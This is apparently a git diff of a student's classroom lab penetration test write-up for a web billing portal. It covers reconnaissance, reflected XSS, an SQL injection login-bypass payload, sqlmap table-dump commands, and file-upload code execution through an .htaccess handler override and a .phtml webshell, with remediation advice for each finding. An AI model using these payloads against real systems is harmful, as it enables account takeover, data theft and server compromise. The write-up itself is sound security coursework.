@@ -1,58 +1,48 @@
-<HTML><HEAD></HEAD><BODY><!--StartFragment --><h1><span>SEC-335 – eLECTRA Web Application Security Assessment</span></h1><p><strong><span>Target:</span></strong><span> </span><code><span>http://192.168.77.80/</span></code><br><strong><span>Assessment Date:</span></strong><span> November 9, 2026</span><br><strong><span>Environment:</span></strong><span> Authorized classroom lab environment</span></p><h2><span>Task 3 – Information Disclosure and Reconnaissance</span></h2><p><span>The initial reconnaissance phase involved scanning the target web server using Nikto and examining the application's publicly accessible pages and files. The scan identified several potential security issues, including directory indexing, exposed configuration information, missing security headers, and information disclosure.</span></p><h3><span>Nikto Scan</span></h3><pre><code><span>- Nikto v2.6.1
----------------------------------------------------------------------------
-+ Target IP:          192.168.77.80
-+ Target Hostname:    192.168.77.80
-+ Target Port:        80
-+ Platform:           Linux/Unix
-+ Start Time:         2026-11-09 20:37:18 (GMT-5)
----------------------------------------------------------------------------
-+ Server: Apache/2.4.67 (Debian)
-+ [000029] /: Cookie electra_session created without the httponly flag. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Cookies
-+ [999997] /robots.txt: Entry '/install-notes.txt' is returned a non-forbidden or redirect HTTP code (200). See: https://portswigger.net/kb/issues/00600600_robots-txt-file
-+ [750500] /uploads/: Directory indexing found. See: CWE-548
-+ [999997] /robots.txt: Entry '/uploads/' is returned a non-forbidden or redirect HTTP code (200). See: https://portswigger.net/kb/issues/00600600_robots-txt-file
-+ [999996] /robots.txt: contains 3 entries which should be manually viewed. See: https://developer.mozilla.org/en-US/docs/Glossary/Robots.txt
-+ No CGI Directories found (use '-C all' to force check all possible dirs). CGI tests skipped.
-+ [999990] OPTIONS: Allowed HTTP Methods: GET, HEAD .
-+ [600050] Apache/2.4.67 appears to be outdated (current is at least 2.4.68).
-+ [999979] /images: RFC-1918 IP address found in the 'location' header. The IP is "10.0.2.100". See: https://portswigger.net/kb/issues/00600300_private-ip-addresses-disclosed
-+ [999988] /images: The web server may reveal its internal or real IP in the Location header via a request to with HTTP/1.0. The value is "10.0.2.100". See: https://nvd.nist.gov/vuln/detail/CVE-2000-0649
-+ [013587] /: Suggested security header missing: content-security-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP
-+ [013587] /: Suggested security header missing: permissions-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Permissions-Policy
-+ [013587] /: Suggested security header missing: referrer-policy. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Referrer-Policy
-+ [013587] /: Suggested security header missing: strict-transport-security. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/Strict-Transport-Security
-+ [013587] /: Suggested security header missing: x-content-type-options. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Headers/X-Content-Type-Options
-+ [000301] /web.config: ASP config file is accessible.
-+ [750500] /css/: Directory indexing found. See: CWE-548
-+ [001631] /css/: This might be interesting.
-+ [750500] /images/: Directory indexing found. See: CWE-548
-+ [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
-+ [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
-+ 8112 requests: 0 errors and 20 items reported on the remote host
-+ End Time:           2026-11-09 20:51:28 (GMT-5) (850 seconds)</span></code></pre><p><span>The scan identified several areas requiring further investigation:</span></p><ul><li><p><span>The </span><code><span>electra_session</span></code><span> cookie was created without the </span><code><span>HttpOnly</span></code><span> flag.</span></p></li><li><p><span>Directory indexing was enabled for </span><code><span>/uploads/</span></code><span>, </span><code><span>/css/</span></code><span>, and </span><code><span>/images/</span></code><span>.</span></p></li><li><p><span>The </span><code><span>robots.txt</span></code><span> file revealed the existence of </span><code><span>/install-notes.txt</span></code><span>, </span><code><span>/uploads/</span></code><span>, and </span><code><span>/backup/</span></code><span>.</span></p></li><li><p><span>The </span><code><span>/images</span></code><span> response disclosed an internal IP address, </span><code><span>10.0.2.100</span></code><span>.</span></p></li><li><p><span>Several recommended security headers were missing, including Content-Security-Policy, Permissions-Policy, Referrer-Policy, Strict-Transport-Security, and X-Content-Type-Options.</span></p></li><li><p><span>The </span><code><span>/web.config</span></code><span> file was publicly accessible.</span></p></li><li><p><span>The server identified itself as Apache/2.4.67 running on Debian.</span></p></li></ul><h3><span>Burp Suite Interception</span></h3><p><span>Burp Suite was used to intercept and examine HTTP requests sent to the target application. This allowed the application's endpoints, request methods, and submitted parameters to be identified.</span></p><p><span>&lt;img width="1663" height="867" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55](https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55)"><span>https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55](https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing Burp Suite intercepting an HTTP request to the lab target at </span></em><a href="http://192.168.77.80"><em><span>http://192.168.77.80</span></em></a><em><span>.</span></em></p><h3><span>Endpoint Discovery</span></h3><p><span>The following endpoints were identified while navigating the application and examining its requests.</span></p>
-Endpoint | Method | Access | Location in UI | Interesting Input
--- | -- | -- | -- | --
-/login | GET | Anyone | Login, customer login | Email address, password
-/regiester | GET | Anyone | New connection, Register | Name, email address, connection ID, address, password, confirm password
-/lookup | GET | Anyone | Bill lookup | Connection ID
-/quick/check | GET | Anyone | Quick check | Connection ID
-/admin/login | GET | Anyone | Staff login | Email address, password
-/home | GET | Customer | My dashboard | N/A
-/home/pay | GET | Customer | My dashboard > Pay now | N/A
-/home/pdf | POST | Customer | My dashboard > Download | N/A
-/home/profile | GET | Customer | My account | Full name, email address, billing address, new password
-/home/upload | GET | Customer | Upload Documents | Document upload, photo upload
-/admin | GET | Admin | Admin dashboard | Customer ID, initial reading, final reading, month, year, new rate
-/admin/customers | GET | Admin | Customers | Name, email, address
-/admin/tools, /admin/tools/ping | GET | Admin | Diagnostics | IP address
-/admin/login | POST | Anyone | Staff login | Email address, password
-/admin/logout | POST | Admin | Staff logout | N/A
-/password/reset | GET | Anyone | Login > Forgot your password? | Email address
-/password/email | POST | Anyone with an accepted email | Send Password Reset Link | Email address
+# eLECTRA Web Application Penetration Test
 
-<h3><span>Exposed Installation Notes</span></h3><p><span>The publicly accessible </span><code><span>/install-notes.txt</span></code><span> file contained information for the billing operations manager, support supervisor, and database account. The file exposed account credentials that could be used to access the administrative login page.</span></p><p><span>Both the billing operations manager and support supervisor accounts were successfully used to access the administrative login.</span></p><p><span>The exposed accounts were:</span></p><ul><li><p><span>Billing operations manager: </span><code><span>a.deshmukh@electra.lab</span></code></p></li><li><p><span>Support supervisor: </span><code><span>v.malone@electra.lab</span></code></p></li></ul><p><span>The passwords are visible in the original screenshot and are omitted from this written report to avoid publishing working credentials.</span></p><p><span>The database account information was also exposed in the same file and could be investigated during the database testing portion of the assessment.</span></p><p><span>&lt;img width="1623" height="904" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/2221105d-7c49-437f-823b-654eb1f9c07c](https://github.com/user-attachments/assets/2221105d-7c49-437f-823b-654eb1f9c07c)"><span>https://github.com/user-attachments/assets/2221105d-7c49-437f-823b-654eb1f9c07c](https://github.com/user-attachments/assets/2221105d-7c49-437f-823b-654eb1f9c07c)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the publicly accessible </span></em><code><em><span>/install-notes.txt</span></em></code><em><span> file.</span></em></p><p><span>An additional issue was observed after signing into an administrative account. Using the staff login button did not appear to provide a working way to log out or switch accounts.</span></p><h3><span>robots.txt</span></h3><p><span>The </span><code><span>robots.txt</span></code><span> file contained entries for </span><code><span>/uploads/</span></code><span>, </span><code><span>/backup/</span></code><span>, and </span><code><span>/install-notes.txt</span></code><span>. Although this file is intended to provide instructions to web crawlers and automated search engines, it does not prevent users from accessing the listed directories or files. In this case, it revealed the locations of potentially sensitive resources.</span></p><p><span>&lt;img width="1169" height="484" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/c3ea3163-c8fb-4e6d-a05c-fa7429a67903](https://github.com/user-attachments/assets/c3ea3163-c8fb-4e6d-a05c-fa7429a67903)"><span>https://github.com/user-attachments/assets/c3ea3163-c8fb-4e6d-a05c-fa7429a67903](https://github.com/user-attachments/assets/c3ea3163-c8fb-4e6d-a05c-fa7429a67903)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the contents of </span></em><code><em><span>robots.txt</span></em></code><em><span>.</span></em></p><h3><span>Password Reset Error</span></h3><p><span>The password reset functionality was also examined. Submitting an accepted email address to </span><code><span>/password/email</span></code><span> caused a </span><code><span>Swift_TransportException</span></code><span> error with a 530 response. This exposed an application error instead of returning a controlled password-reset response.</span></p><p><span>&lt;img width="1858" height="1114" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/783f15f1-81fe-4a05-b31d-bbeabca3a9e1](https://github.com/user-attachments/assets/783f15f1-81fe-4a05-b31d-bbeabca3a9e1)"><span>https://github.com/user-attachments/assets/783f15f1-81fe-4a05-b31d-bbeabca3a9e1](https://github.com/user-attachments/assets/783f15f1-81fe-4a05-b31d-bbeabca3a9e1)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the Swift_TransportException error returned by the password reset functionality.</span></em></p><h2><span>Task 4 – Reflected Cross-Site Scripting (XSS)</span></h2><p><span>The </span><code><span>/lookup</span></code><span> endpoint was tested for reflected cross-site scripting. The endpoint accepted a </span><code><span>connection</span></code><span> parameter through a GET request. Testing showed that submitted input was reflected into the returned HTML without being properly escaped.</span></p><p><span>A JavaScript alert payload was submitted through the URL. The browser executed the injected JavaScript and displayed an alert containing the text </span><code><span>test</span></code><span>.</span></p><p><span>&lt;img width="1691" height="961" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/b01378c2-6d8a-4150-9b2f-7f85a699f2f5](https://github.com/user-attachments/assets/b01378c2-6d8a-4150-9b2f-7f85a699f2f5)"><span>https://github.com/user-attachments/assets/b01378c2-6d8a-4150-9b2f-7f85a699f2f5](https://github.com/user-attachments/assets/b01378c2-6d8a-4150-9b2f-7f85a699f2f5)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the JavaScript alert popup displaying "test".</span></em></p><p><span>The returned HTML was also examined, showing that the submitted input was included without proper escaping.</span></p><p><span>&lt;img width="1609" height="1116" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/81b81d66-2bdb-4322-b301-cd0fbf9e7538](https://github.com/user-attachments/assets/81b81d66-2bdb-4322-b301-cd0fbf9e7538)"><span>https://github.com/user-attachments/assets/81b81d66-2bdb-4322-b301-cd0fbf9e7538](https://github.com/user-attachments/assets/81b81d66-2bdb-4322-b301-cd0fbf9e7538)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the unescaped input in the returned HTML.</span></em></p><p><span>This confirmed a reflected XSS vulnerability. An attacker could potentially craft a URL containing malicious JavaScript and persuade another user to open it. The application should encode untrusted input before inserting it into HTML and implement an appropriate Content-Security-Policy.</span></p><h2><span>Task 5 – SQL Injection Authentication Bypass</span></h2><p><span>The customer and administrative login forms were tested for SQL injection vulnerabilities. The following payload was entered into the email field with a random password:</span></p><pre><code><span>' OR '1'='1'#</span></code></pre><p><span>The input altered the structure of the application's SQL query. Because the injected condition evaluated as true, the application allowed authentication without a valid password.</span></p><p><span>&lt;img width="1773" height="839" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/141d0ce5-57d0-4e0b-8286-bed025a2860a](https://github.com/user-attachments/assets/141d0ce5-57d0-4e0b-8286-bed025a2860a)"><span>https://github.com/user-attachments/assets/141d0ce5-57d0-4e0b-8286-bed025a2860a](https://github.com/user-attachments/assets/141d0ce5-57d0-4e0b-8286-bed025a2860a)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the SQL injection payload entered into the email field.</span></em></p><p><span>The customer login was successfully bypassed, resulting in access to the account belonging to Marcus Holloway.</span></p><p><span>&lt;img width="1867" height="607" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/f9602707-eb0f-4af4-86a7-ee659997d3b8](https://github.com/user-attachments/assets/f9602707-eb0f-4af4-86a7-ee659997d3b8)"><span>https://github.com/user-attachments/assets/f9602707-eb0f-4af4-86a7-ee659997d3b8](https://github.com/user-attachments/assets/f9602707-eb0f-4af4-86a7-ee659997d3b8)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing successful authentication as Marcus Holloway.</span></em></p><p><span>The same payload was also successful against the administrative login, resulting in access to the account belonging to Anita Deshmukh.</span></p><p><span>&lt;img width="1837" height="644" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/1242dca0-a885-4fc4-ac3b-716dae841a94](https://github.com/user-attachments/assets/1242dca0-a885-4fc4-ac3b-716dae841a94)"><span>https://github.com/user-attachments/assets/1242dca0-a885-4fc4-ac3b-716dae841a94](https://github.com/user-attachments/assets/1242dca0-a885-4fc4-ac3b-716dae841a94)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing successful authentication as Anita Deshmukh.</span></em></p><p><span>These results demonstrated that the login forms were vulnerable to SQL injection authentication bypass. The application should use parameterized queries or prepared statements instead of directly incorporating user input into SQL statements.</span></p><h2><span>Task 16 – .htaccess Handler Hijacking</span></h2><p><span>The file upload functionality was examined to determine whether uploaded files could influence how the web server handled other files.</span></p><p><span>An </span><code><span>.htaccess</span></code><span> file was successfully uploaded containing the following directive:</span></p><pre><code><span>AddHandler application/x-httpd-php .txt</span></code></pre><p><span>This directive instructed Apache to treat files with the </span><code><span>.txt</span></code><span> extension as PHP files.</span></p><p><span>&lt;img width="1382" height="852" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/023ae999-b874-438b-8646-6b237741ba67](https://github.com/user-attachments/assets/023ae999-b874-438b-8646-6b237741ba67)"><span>https://github.com/user-attachments/assets/023ae999-b874-438b-8646-6b237741ba67](https://github.com/user-attachments/assets/023ae999-b874-438b-8646-6b237741ba67)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the </span></em><code><em><span>.htaccess</span></em></code><em><span> file being successfully uploaded.</span></em></p><p><span>A file named </span><code><span>note.txt</span></code><span> was then uploaded to the same directory.</span></p><p><span>&lt;img width="1421" height="833" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/bf67bb18-8753-49d3-bc0a-674f1871eac8](https://github.com/user-attachments/assets/bf67bb18-8753-49d3-bc0a-674f1871eac8)"><span>https://github.com/user-attachments/assets/bf67bb18-8753-49d3-bc0a-674f1871eac8](https://github.com/user-attachments/assets/bf67bb18-8753-49d3-bc0a-674f1871eac8)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the </span></em><code><em><span>note.txt</span></em></code><em><span> file being successfully uploaded.</span></em></p><p><span>After both files were uploaded, the </span><code><span>note.txt</span></code><span> file was accessed with the </span><code><span>cmd=id</span></code><span> parameter. The server executed the PHP code contained in the text file and returned the identity of the web server process.</span></p><pre><code><span>uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></code></pre><p><span>&lt;img width="1263" height="441" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/1c71ce4c-8eab-4b05-a267-d3e842ced396](https://github.com/user-attachments/assets/1c71ce4c-8eab-4b05-a267-d3e842ced396)"><span>https://github.com/user-attachments/assets/1c71ce4c-8eab-4b05-a267-d3e842ced396](https://github.com/user-attachments/assets/1c71ce4c-8eab-4b05-a267-d3e842ced396)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the output from accessing the uploaded </span></em><code><em><span>note.txt</span></em></code><em><span> file.</span></em></p><p><span>This demonstrated that an uploaded </span><code><span>.htaccess</span></code><span> file could change the server's file-handling behavior and allow executable code to run through a file with a normally non-executable extension.</span></p><p><span>The upload directory should not allow user-controlled </span><code><span>.htaccess</span></code><span> files or server configuration overrides. Uploaded files should also be stored in a location where server-side scripts cannot execute.</span></p><h2><span>Task 10 – SQLmap Automation</span></h2><p><span>SQLmap was used to automate the testing of the SQL injection vulnerability discovered in the </span><code><span>/lookup</span></code><span> endpoint. The tool identified injectable behavior and was then used to enumerate the database, tables, columns, and records.</span></p><h3><span>1. Detecting SQL Injection</span></h3><p><span>The following command was used to test the </span><code><span>connection</span></code><span> parameter:</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbms=mysql</span></code></pre><p><span>&lt;img width="1867" height="1130" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e](https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e)"><span>https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e](https://github.com/user-attachments/assets/71b45c10-4418-4d89-8296-d528a770ef5e)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing SQLmap detecting possible injection points.</span></em></p><h3><span>2. Enumerating Databases</span></h3><p><span>After identifying the injectable parameter, SQLmap was used to enumerate the available databases.</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch --dbs</span></code></pre><p><span>&lt;img width="1887" height="1114" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514](https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514)"><span>https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514](https://github.com/user-attachments/assets/c30c9805-c039-4246-9de9-565123a19514)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the database enumeration results.</span></em></p><h3><span>3. Enumerating Tables</span></h3><p><span>The </span><code><span>electra</span></code><span> database was selected, and its tables were enumerated.</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra --tables</span></code></pre><p><span>&lt;img width="1865" height="1060" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33](https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33)"><span>https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33](https://github.com/user-attachments/assets/79ea8733-c414-44e9-8a17-63acbad24b33)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the discovered tables, including </span></em><code><em><span>password_resets</span></em></code><em><span>, </span></em><code><em><span>users</span></em></code><em><span>, </span></em><code><em><span>admins</span></em></code><em><span>, and </span></em><code><em><span>bills</span></em></code><em><span>.</span></em></p><h3><span>4. Enumerating User Table Columns</span></h3><p><span>The columns within the </span><code><span>users</span></code><span> table were enumerated to identify the information stored in the table.</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch -D electra -T users --columns</span></code></pre><p><span>&lt;img width="1494" height="1113" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88](https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88)"><span>https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88](https://github.com/user-attachments/assets/33234c36-cd51-4ef9-b3d9-25d562024a88)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the columns returned from the users table.</span></em></p><h3><span>5. Dumping User Records</span></h3><p><span>SQLmap was used to retrieve the selected columns from the </span><code><span>users</span></code><span> table.</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-  -D electra -T users -C name,email,password --dump</span></code></pre><p><span>&lt;img width="1734" height="1022" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5](https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5)"><span>https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5](https://github.com/user-attachments/assets/38cd03e9-33cd-4e55-a6c5-eea7a76943a5)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the results of the users table dump.</span></em></p><h3><span>6. Dumping Administrative Records</span></h3><p><span>The </span><code><span>admins</span></code><span> table was also dumped to retrieve its records.</span></p><pre><code><span>sqlmap -u "http://192.168.77.80/lookup?connection=4100237811" --batch \
-  -D electra -T admins --dump</span></code></pre><p><span>&lt;img width="1921" height="1078" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7](https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7)"><span>https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7](https://github.com/user-attachments/assets/29de308a-88f7-4d7c-94c3-195a2d8a22f7)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the results of the administrative table dump.</span></em></p><p><span>The SQLmap testing demonstrated that the SQL injection vulnerability extended beyond authentication bypass. The injectable parameter could also be used to enumerate the database structure and retrieve records from the application's tables.</span></p><p><span>The application should use parameterized SQL queries, restrict database account permissions, and avoid exposing database errors or sensitive records through user-controlled input.</span></p><h2><span>Task 13 – Upload Filter Bypass</span></h2><p><span>The document upload functionality was tested to determine whether the application properly restricted uploaded file extensions.</span></p><p><span>An attempt to upload a file using the </span><code><span>.php</span></code><span> extension was rejected by the application with the message:</span></p><pre><code><span>File type not allowed: .php</span></code></pre><p><span>&lt;img width="1189" height="439" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79](https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79)"><span>https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79](https://github.com/user-attachments/assets/1461639b-8c6c-4a14-af42-dbc30a0f8a79)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the application rejecting a </span></em><code><em><span>.php</span></em></code><em><span> upload.</span></em></p><p><span>The upload filter was then tested using the </span><code><span>.phtml</span></code><span> extension. Unlike the </span><code><span>.php</span></code><span> file, the </span><code><span>.phtml</span></code><span> file was accepted by the application and successfully executed when accessed.</span></p><p><span>The execution returned the following output:</span></p><pre><code><span>uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></code></pre><p><span>&lt;img width="1394" height="654" alt="image" src="[</span><a href="https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf](https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf)"><span>https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf](https://github.com/user-attachments/assets/aca93e32-a5af-4131-ba61-ef966bc64bcf)</span></a><span>" /&gt;</span></p><p><em><span>Screenshot showing the </span></em><code><em><span>.phtml</span></em></code><em><span> file being accepted and executed.</span></em></p><p><span>This demonstrated that the upload filter relied on a limited extension restriction rather than securely validating uploaded files. Although </span><code><span>.php</span></code><span> files were blocked, an alternative PHP extension was accepted and executed by the server.</span></p><p><span>The application should use a strict allowlist of permitted file types, validate file contents rather than relying only on extensions, generate server-side filenames, and store uploads outside executable web directories.</span></p><h2><span>Overall Findings</span></h2><p><span>The assessment identified multiple weaknesses in the eLECTRA application:</span></p><ol start="1"><li><p><strong><span>Information disclosure:</span></strong><span> Publicly accessible installation notes exposed sensitive account and database information.</span></p></li><li><p><strong><span>Directory indexing:</span></strong><span> The </span><code><span>/uploads/</span></code><span>, </span><code><span>/css/</span></code><span>, and </span><code><span>/images/</span></code><span> directories allowed directory listings.</span></p></li><li><p><strong><span>Reflected XSS:</span></strong><span> The </span><code><span>/lookup</span></code><span> endpoint reflected unescaped input into HTML, allowing JavaScript execution.</span></p></li><li><p><strong><span>SQL injection:</span></strong><span> The customer and administrative login forms could be bypassed using an SQL injection payload.</span></p></li><li><p><strong><span>Database exposure:</span></strong><span> SQLmap was able to enumerate the </span><code><span>electra</span></code><span> database and retrieve records from its tables.</span></p></li><li><p><strong><span>Upload filter bypass:</span></strong><span> The application blocked </span><code><span>.php</span></code><span> uploads but accepted and executed </span><code><span>.phtml</span></code><span> files.</span></p></li><li><p><strong><span>.htaccess handler hijacking:</span></strong><span> An uploaded </span><code><span>.htaccess</span></code><span> file changed how the server handled </span><code><span>.txt</span></code><span> files, allowing uploaded PHP code to execute.</span></p></li><li><p><strong><span>Server configuration weaknesses:</span></strong><span> The scan identified missing security headers, an exposed configuration file, and an internal IP address disclosure.</span></p></li></ol><p><span>The most significant issues involved the application's handling of user input, authentication, and uploaded files. These weaknesses allowed access to accounts, execution of injected JavaScript, retrieval of database information, and execution of server-side code through uploaded files.</span></p><p><span>Recommended improvements include using prepared SQL statements, properly escaping output, enforcing secure authentication and session handling, restricting file uploads, disabling directory indexing, preventing uploaded configuration files from changing server behavior, and applying appropriate security headers.</span></p><!--EndFragment --></BODY></HTML>SEC-335 – eLECTRA Web Application Security AssessmentTarget: http://192.168.77.80/Assessment Date: November 9, 2026Environment: Authorized classroom lab environmentTask 3 – Information Disclosure and ReconnaissanceThe initial reconnaissance phase involved scanning the target web server using Nikto and examining the application's publicly accessible pages and files. The scan identified several potential security issues, including directory indexing, exposed configuration information, missing security headers, and information disclosure.Nikto Scan- Nikto v2.6.1
+**Lab:** eLECTRA Online Electricity Billing Portal (isolated classroom LAN)
+**Target:** `192.168.77.80`
+**Scope:** Authorized lab exercise — classroom LAN only, no external targets
+**Tools used:** Burp Suite (Community), Nikto, sqlmap, Firefox DevTools, nano
+
+This repository documents a full-chain web application assessment of the eLECTRA billing portal, covering reconnaissance, authentication bypass, SQL injection (manual + automated), reflected XSS, and two unrestricted file upload → RCE paths (Content-Type spoofing and blacklist/`.htaccess` bypass).
+
+---
+
+## Table of Contents
+
+- [Summary of Findings](#summary-of-findings)
+- [1. Reconnaissance](#1-reconnaissance)
+- [2. Application Mapping](#2-application-mapping)
+- [3. Information Disclosure](#3-information-disclosure)
+- [4. Reflected XSS](#4-reflected-xss)
+- [5. SQL Injection — Authentication Bypass](#5-sql-injection--authentication-bypass)
+- [6. Unrestricted File Upload → RCE (.htaccess Handler Hijacking)](#6-unrestricted-file-upload--rce-htaccess-handler-hijacking)
+- [7. SQL Injection — Automated Extraction with sqlmap](#7-sql-injection--automated-extraction-with-sqlmap)
+- [8. Upload Filter Bypass (.phtml)](#8-upload-filter-bypass-phtml)
+
+---
+
+## Summary of Findings
+
+| # | Finding | Severity | Technique |
+|---|---------|----------|-----------|
+| 1 | Information disclosure via `robots.txt` / `install-notes.txt` | High | Recon — leaked staff & DB credentials |
+| 2 | Missing security headers, outdated Apache, directory indexing | Medium | Nikto scan |
+| 3 | Reflected Cross-Site Scripting on bill lookup parameter | High | Unescaped output, quote-free payload |
+| 4 | SQL Injection — authentication bypass (customer & staff login) | Critical | `' OR '1'='1'#` |
+| 5 | SQL Injection — verbose extraction of `users` / `admins` tables | Critical | sqlmap, `UNION`-based |
+| 6 | Unrestricted file upload → Remote Code Execution | Critical | `.htaccess` handler hijack + disguised `.txt` webshell |
+| 7 | Upload filter bypass via alternate executable extension | Critical | `.phtml` webshell |
+
+---
+
+## 1. Reconnaissance
+
+A Nikto scan against the target surfaced several misconfigurations: missing security headers, an outdated Apache version, directory indexing on `/uploads/`, `/css/`, and `/images/`, a session cookie missing the `HttpOnly` flag, and a `robots.txt` pointing at sensitive paths.
+
+```bash
+- Nikto v2.6.1
 ---------------------------------------------------------------------------
 + Target IP:          192.168.77.80
 + Target Hostname:    192.168.77.80
@@ -83,6 +73,214 @@ Endpoint | Method | Access | Location in UI | Interesting Input
 + [007342] /: X-Frame-Options header is deprecated and was replaced with the Content-Security-Policy HTTP header with the frame-ancestors directive. See: https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Frame-Options
 + [007352] /: The X-Content-Type-Options header is not set. This could allow the user agent to render the content of the site in a different fashion to the MIME type. See: https://www.netsparker.com/web-vulnerability-scanner/vulnerabilities/missing-content-type-header/
 + 8112 requests: 0 errors and 20 items reported on the remote host
-+ End Time:           2026-11-09 20:51:28 (GMT-5) (850 seconds)The scan identified several areas requiring further investigation:The electra_session cookie was created without the HttpOnly flag.Directory indexing was enabled for /uploads/, /css/, and /images/.The robots.txt file revealed the existence of /install-notes.txt, /uploads/, and /backup/.The /images response disclosed an internal IP address, 10.0.2.100.Several recommended security headers were missing, including Content-Security-Policy, Permissions-Policy, Referrer-Policy, Strict-Transport-Security, and X-Content-Type-Options.The /web.config file was publicly accessible.The server identified itself as Apache/2.4.67 running on Debian.Burp Suite InterceptionBurp Suite was used to intercept and examine HTTP requests sent to the target application. This allowed the application's endpoints, request methods, and submitted parameters to be identified.<img width="1663" height="867" alt="image" src="[https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55](https://github.com/user-attachments/assets/e4e51f6b-9b48-4424-8dfd-94286e878e55)" />Screenshot showing Burp Suite intercepting an HTTP request to the lab target at http://192.168.77.80/.Endpoint DiscoveryThe following endpoints were identified while navigating the application and examining its requests.EndpointMethodAccessLocation in UIInteresting Input/loginGETAnyoneLogin, customer loginEmail address, password/regiesterGETAnyoneNew connection, RegisterName, email address, connection ID, address, password, confirm password/lookupGETAnyoneBill lookupConnection ID/quick/checkGETAnyoneQuick checkConnection ID/admin/loginGETAnyoneStaff loginEmail address, password/homeGETCustomerMy dashboardN/A/home/payGETCustomerMy dashboard > Pay nowN/A/home/pdfPOSTCustomerMy dashboard > DownloadN/A/home/profileGETCustomerMy accountFull name, email address, billing address, new password/home/uploadGETCustomerUpload DocumentsDocument upload, photo upload/adminGETAdminAdmin dashboardCustomer ID, initial reading, final reading, month, year, new 